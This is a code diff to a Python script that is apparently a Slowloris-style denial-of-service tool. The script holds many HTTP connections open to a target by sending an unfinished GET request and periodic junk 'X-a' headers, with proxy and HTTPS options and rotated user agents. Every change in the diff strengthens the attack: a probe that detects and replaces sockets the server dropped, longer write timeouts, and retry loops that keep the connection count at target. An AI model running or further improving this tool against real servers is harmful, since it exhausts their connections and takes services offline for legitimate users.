@@ -1,14 +1,26 @@
 #!/usr/bin/env python3
 import argparse
 import csv
+import errno
 import ipaddress
 import logging
 import os
 import random
+import select
 import socket
 import sys
 import time
 from datetime import datetime, timezone
+
+try:
+    import ssl as _ssl
+except ImportError:  # pragma: no cover
+    _ssl = None
+
+CONNECT_TIMEOUT = 4
+# FIX: writes get their own, much longer budget. A 4s sendall timeout dropped
+# sockets the moment the server's receive window filled up.
+WRITE_TIMEOUT = 30
 
 # Funções de parsing de argumentos.
 parser = argparse.ArgumentParser(
@@ -82,7 +94,7 @@ parser.add_argument(
     default=True,
     metavar="PATH",
     help="Write a timestamped CSV event log to PATH. Enabled by default with an "
-         "auto-generated filename; pass a path to choose one.",
+    "auto-generated filename; pass a path to choose one.",
 )
 parser.add_argument(
     "--no-csv",
@@ -285,6 +297,46 @@ def is_ip(host):
         return False
 
 
+# FIX: liveness probe. Without this the list fills with connections the server
+# already dropped, and every send into a dead peer's buffer looks successful.
+def is_alive(s):
+    """True while the peer is still holding the connection open.
+
+    select() reports readability without blocking; a zero-length read on a
+    readable socket means EOF, i.e. the server gave up on us. A readable
+    socket that returns data is fine — we discard the body, we don't need it.
+    """
+    try:
+        pending = getattr(s, "pending", None)
+        if pending is not None and pending() > 0:
+            return s.recv(4096) != b""
+        r, _, _ = select.select([s], [], [], 0)
+        if not r:
+            return True
+        return s.recv(4096) != b""
+    except (BlockingIOError, InterruptedError):
+        return True
+    except OSError as e:
+        if _ssl is not None and isinstance(e, _ssl.SSLWantReadError):
+            return True
+        if e.errno in (errno.EAGAIN, errno.EWOULDBLOCK):
+            return True
+        return False
+    except ValueError:
+        return False  # descriptor already closed
+
+
+def drop(i):
+    """Remove socket at index i in O(1) via swap-with-last."""
+    s = list_of_sockets[i]
+    list_of_sockets[i] = list_of_sockets[-1]
+    list_of_sockets.pop()
+    try:
+        s.close()
+    except OSError:
+        pass
+
+
 def resolve(host, port):
     """Resolve host to an address literal. Returns (ip, family)."""
     try:
@@ -313,7 +365,9 @@ def init_socket(ip: str, sid: str = "", host: str = "", family: int = socket.AF_
         host=host,
     )
     s = socket.socket(family, socket.SOCK_STREAM)
-    s.settimeout(4)
+    # FIX: 4s covers the connect (and TLS handshake) only. Writes get their own
+    # budget further down, once the connection exists.
+    s.settimeout(CONNECT_TIMEOUT)
 
     if args.https:
         ctx = ssl.create_default_context()
@@ -338,6 +392,9 @@ def init_socket(ip: str, sid: str = "", host: str = "", family: int = socket.AF_
             pass
         raise
 
+    # FIX: separate write budget, so a stalled peer doesn't cost us the socket.
+    s.settimeout(WRITE_TIMEOUT)
+
     s.send_line(f"GET /?{random.randint(0, 2000)} HTTP/1.1")
 
     default_port = 443 if args.https else 80
@@ -349,7 +406,8 @@ def init_socket(ip: str, sid: str = "", host: str = "", family: int = socket.AF_
         ua = random.choice(user_agents)
 
     s.send_header("User-Agent", ua)
-    s.send_header("Accept-language", "en-US,en,q=0.5")
+    # FIX: correct casing, cosmetic but cheap.
+    s.send_header("Accept-Language", "en-US,en,q=0.5")
 
     log_event(
         "connect_ok",
@@ -373,39 +431,56 @@ def new_socket(sid):
 def iterations():
     logging.info("Sending Headers...")
     logging.info("Socket count: %s", len(list_of_sockets))
-    for s in list(list_of_sockets):
+
+    # FIX: index loop + swap-pop, O(1) removal instead of list.remove().
+    i = 0
+    while i < len(list_of_sockets):
+        s = list_of_sockets[i]
+        sid = getattr(s, "_sid", "")
         try:
             s.send_header("X-a", random.randint(1, 5000))
-            log_event("keepalive_sent", level=logging.DEBUG, socket_id=s._sid)
         except socket.error as e:
             log_event(
                 "socket_lost",
                 level=logging.DEBUG,
-                socket_id=getattr(s, "_sid", ""),
+                socket_id=sid,
                 error=type(e).__name__,
             )
-            list_of_sockets.remove(s)
-            try:
-                s.close()
-            except OSError:
-                pass
+            drop(i)
+            continue
+
+        # FIX: confirm the peer is still there before counting it as alive.
+        if not is_alive(s):
+            log_event(
+                "socket_lost",
+                level=logging.DEBUG,
+                socket_id=sid,
+                error="peer_closed",
+            )
+            drop(i)
+            continue
+
+        log_event("keepalive_sent", level=logging.DEBUG, socket_id=sid)
+        i += 1
 
     diff = args.sockets - len(list_of_sockets)
     if diff <= 0:
         return
 
     logging.info("Creating %s new sockets...", diff)
-    for i in range(diff):
-        sid = f"r{i:04d}"
+    # FIX: bounded consecutive-failure count instead of break-on-first-error,
+    # so one refusal doesn't strand the run below target forever.
+    fails = 0
+    while len(list_of_sockets) < args.sockets and fails < 5:
+        sid = f"r{len(list_of_sockets):04d}"
         try:
             s = new_socket(sid)
-            if not s:
-                continue
             s._sid = sid
             list_of_sockets.append(s)
+            fails = 0
         except socket.error as e:
             logging.debug("Failed to create new socket: %s", e)
-            break
+            fails += 1
 
 
 # Função main
@@ -417,7 +492,9 @@ def main():
 
     if args.useproxy:
         # SOCKS5 resolve remotamente; mantém o nome para o DNS do lado do proxy.
-        _target_ip, _target_family = args.url, socket.AF_INET
+        _target_ip = args.url
+        # FIX: a v6 literal still needs AF_INET6, proxy or not.
+        _target_family = socket.AF_INET6 if ":" in args.url else socket.AF_INET
     else:
         try:
             _target_ip, _target_family = resolve(args.url, args.port)
@@ -442,6 +519,8 @@ def main():
 
     logging.info("Creating Sockets...")
     t_start = time.monotonic()
+    # FIX: keep going on individual failures up to a threshold.
+    fails = 0
     for i in range(socket_count):
         sid = f"s{i:04d}"
         try:
@@ -449,9 +528,13 @@ def main():
             s = new_socket(sid)
         except socket.error as e:
             logging.debug(e)
-            break
+            fails += 1
+            if fails >= 5:
+                break
+            continue
         s._sid = sid
         list_of_sockets.append(s)
+        fails = 0
 
     log_event("sockets_ready", count=len(list_of_sockets))
 
@@ -466,18 +549,21 @@ def main():
                 logging.debug("Error in iteration: %s", e)
                 log_event("iteration_error", level=logging.DEBUG, error=repr(e))
             logging.debug("Sleeping for %d seconds", args.delay)
-            time.sleep(args.delay)
+            # FIX: Ctrl-C during the sleep now exits cleanly instead of
+            # skipping the "Stopping..." message.
+            try:
+                time.sleep(args.delay)
+            except KeyboardInterrupt:
+                logging.info("Stopping...")
+                break
     finally:
         log_event(
             "stop",
             sockets_alive=len(list_of_sockets),
             uptime_s=f"{time.monotonic() - t_start:.1f}",
         )
-        for s in list_of_sockets:
-            try:
-                s.close()
-            except OSError:
-                pass
+        while list_of_sockets:
+            drop(len(list_of_sockets) - 1)
         if csv_handler:
             csv_handler.close()
 
